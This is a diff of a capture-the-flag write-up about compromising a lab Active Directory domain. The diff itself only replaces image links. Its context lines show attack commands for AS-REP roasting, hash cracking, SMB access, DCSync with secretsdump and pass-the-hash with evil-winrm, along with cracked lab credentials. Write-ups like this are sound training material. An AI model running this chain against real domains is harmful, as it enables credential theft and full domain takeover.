@@ -25,7 +25,7 @@ CrackMapExec's SMB module was used to enumerate the domain name.
 crackmapexec smb 10.64.145.19
 ```
 
-![[Pasted image 20261209184534.png]]
+<img width="1100" height="32" alt="Pasted image 20261209184534" src="https://github.com/user-attachments/assets/065bfaed-39bc-44b1-8249-c86f21e05ff3" />
 
 This revealed the domain name as **spookysec.local**.
 
@@ -67,7 +67,7 @@ With valid usernames in hand, AS-REP Roasting was attempted to target accounts w
 python3.9 /opt/impacket/examples/GetNPUsers.py spookysec.local/ -dc-ip 10.64.145.19 -usersfile users.txt -no-pass -format hashcat
 ```
 
-![[Pasted image 20261209184648.png]]
+<img width="1100" height="288" alt="Pasted image 20261209184648" src="https://github.com/user-attachments/assets/27dc39fa-322c-4092-9ace-56c1719b990e" />
 
 This recovered an AS-REP roastable hash for **[svc-admin@spookysec.local](mailto:svc-admin@spookysec.local)**.
 
@@ -79,7 +79,7 @@ The hash was cracked offline using Hashcat with a provided password list.
 hashcat -m 18200 Hash.txt passwords.txt
 ```
 
-![[Pasted image 20261209184828.png]]
+<img width="1100" height="489" alt="Pasted image 20261209184828" src="https://github.com/user-attachments/assets/2fc0f1b8-42bf-4268-936d-14832347de6e" />
 
 Result: **svc-admin : management2005**
 
@@ -91,7 +91,7 @@ The cracked credentials were used to enumerate and access SMB shares.
 netexec smb 10.64.145.19 -u 'svc-admin' -p 'management2005' --shares
 ```
 
-![[Pasted image 20261209184908.png]]
+<img width="1100" height="176" alt="Pasted image 20261209184908" src="https://github.com/user-attachments/assets/faeed783-9c98-4de6-b795-4e42b2661123" />
 
 A share named **backup** stood out and was connected to.
 
@@ -99,7 +99,7 @@ A share named **backup** stood out and was connected to.
 smbclient //10.64.145.19/backup -U 'svc-admin'
 ```
 
-![[Pasted image 20261209184931.png]]
+<img width="1100" height="211" alt="Pasted image 20261209184931" src="https://github.com/user-attachments/assets/e45f2c58-2c05-4148-aec2-8bf3582c82dc" />
 
 #### 7. Recovering Backup Credentials
 
@@ -123,7 +123,7 @@ No other useful files were found in the remaining accessible shares.
 
 The backup account turned out to be a dedicated Domain Controller `backup user` with "`Replicating Directory Changes All"` privilege — meaning `it can sync all AD changes, including password hashes.
 
-![[Pasted image 20261209185120.png]]
+<img width="1100" height="532" alt="Pasted image 20261209185111" src="https://github.com/user-attachments/assets/93321f06-30c5-4898-9fd3-a6acb4cee533" />
 
 Knowing this, secretsdump was used to pull every password hash this account has access to directly from the domain controller. We request syncing just by logging to backup account?
 
@@ -131,7 +131,7 @@ Knowing this, secretsdump was used to pull every password hash this account has 
 secretsdump.py spookysec.local/backup:backup2517860@10.64.145.19
 ```
 
-![[Pasted image 20261209185249.png]]
+<img width="1100" height="707" alt="Pasted image 20261209185249" src="https://github.com/user-attachments/assets/1dd673e9-1df7-4fcf-b2a8-7afd788c858a" />
 
 This revealed the Administrator's NTLM hash: **Administrator:500:aad3b435b51404eeaad3b435b51404ee:0e0363213e37b94221497260b0bcb4...**
 
@@ -143,7 +143,7 @@ The Administrator's NTLM hash was used directly for a pass-the-hash attack via e
 evil-winrm -i 10.64.145.19 -u 'Administrator' -H '0e0363213e37b94221497260b0bcb4...'
 ```
 
-![[Pasted image 20261209185322.png]]
+<img width="1100" height="232" alt="Pasted image 20261209185322" src="https://github.com/user-attachments/assets/3bcf8d36-8b39-4621-b1fb-7a59335b0f24" />
 
 This granted full administrative control over the domain, and the flags were retrieved from each user's desktop (Administrator, backup, svc-admin).
 
